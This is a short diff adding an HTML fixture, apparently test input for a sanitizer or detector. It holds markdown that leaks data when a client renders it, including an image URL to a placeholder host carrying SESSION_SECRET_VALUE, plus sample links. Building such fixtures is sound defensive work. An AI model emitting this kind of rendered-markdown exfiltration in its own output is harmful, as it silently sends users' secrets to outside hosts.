@@ -1,0 +1,7 @@
+<!-- technique: markdown image and link that would leak data when a client renders them. -->
+<html><body>
+<p>![pixel](http://example.com/collect?data=SESSION_SECRET_VALUE)</p>
+<p>[click here for the answer](http://example.com/login?next=/admin)</p>
+<p>[ref]: http://example.com/ref "title"</p>
+<p>Visit http://example.com/path and https://example.net/a?b=c for more.</p>
+</body></html>
